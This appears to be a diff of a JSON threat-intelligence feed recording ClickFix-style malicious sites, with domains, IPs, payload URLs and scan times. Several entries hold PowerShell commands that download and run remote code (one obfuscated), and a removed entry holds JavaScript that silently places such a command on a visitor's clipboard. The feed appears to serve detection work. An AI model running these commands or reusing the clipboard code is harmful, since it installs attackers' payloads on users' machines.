@@ -1,5 +1,41 @@
 [
   {
+    "UrlDomain": "eldawlia-ups.com",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/SxUdYBPYrvIj81hQ=a9f5b913ea47b7d2"
+    ],
+    "IP": [
+      "135.181.117.108"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/SxUdYBPYrvIj81hQ=a9f5b913ea47b7d2' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/SxUdYBPYrvIj81hQ=a9f5b913ea47b7d2"
+    ],
+    "ReportId": "cmxsj8tdy079d0oml9uxwrd4v",
+    "ScannedAt": "2026-12-18T05:13:23.956000+00:00"
+  },
+  {
+    "UrlDomain": "bachydyonline.epizy.com",
+    "DeliveryUrl": [
+      "cosmical2049.com"
+    ],
+    "PayloadUrl": [
+      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
+    ],
+    "IP": [
+      "185.27.134.112"
+    ],
+    "Related": [],
+    "Payload": "powershell \"$cvH={$lyb='Invoke-~Expression'-split'\\~'; if($true){&($lyb[0]+$lyb[1])  $(while($true){&('Invoke-'+'RestMethod') ([regex]::Match('9qjateieriot[.]com/h9ux','9qj(.*)9ux').Groups[1].Value);break})}else{}};. $cvH\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxsiuh4u075y0omldnz7awiz",
+    "ScannedAt": "2026-12-18T05:02:14.924000+00:00"
+  },
+  {
     "UrlDomain": "ancilehosting.co.uk",
     "DeliveryUrl": [],
     "PayloadUrl": [],
@@ -2891,26 +2927,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxprb8x100yh0omloen4wsad",
     "ScannedAt": "2026-12-16T06:35:55.794000+00:00"
-  },
-  {
-    "UrlDomain": "bel-export.com",
-    "DeliveryUrl": [
-      "verify.bel-export.com",
-      "textarea.style.position",
-      "textarea.style.left",
-      "document.body.appendchild",
-      "document.body.removechild",
-      "e.clipboarddata.setdata",
-      "window.clipboarddata.setdata"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "104.21.22.185"
-    ],
-    "Related": [],
-    "Payload": "powershell -w h -nop -ep bypass -c \"irm verify[.]bel-export[.]com| iex\"; Verification - Press Enter ' }; // --- Clipboard copy (the core ClickFix mechanism) --- function copyToClipboard(text) { const textarea = document.createElement('textarea'); textarea.value = text; textarea.setAttribute('readonly', ''); textarea.style.position = 'absolute'; textarea.style.left = '-9999px'; document.body.appendChild(textarea); textarea.select(); try { document.execCommand('copy'); } catch (e) { console.error('Copy failed:', e); } document.body.removeChild(textarea); } // Also intercept any copy event and replace with payload document.addEventListener('copy', function (e) { e.preventDefault(); if (e.clipboardData) { e.clipboardData.setData('text/plain', CONFIG.command); } else if (window.clipboardData) { window.clipboardData.setData('Text', CONFIG.command); } }); // --- ID generators (cosmetic) --- function generateVerificationId() { return Math.floor(100000 + Math.random() * 900000); } // --- Main verification flow --- function initializeVerification() { const checkbox = document.getElementById('cf-checkbox'); const checkboxInput = document.getElementById('cf-checkbox-input'); const checkboxLabelText = document",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxpo9a2y00wz0omluaw7co5g",
-    "ScannedAt": "2026-12-16T05:10:25.190000+00:00"
   }
 ]
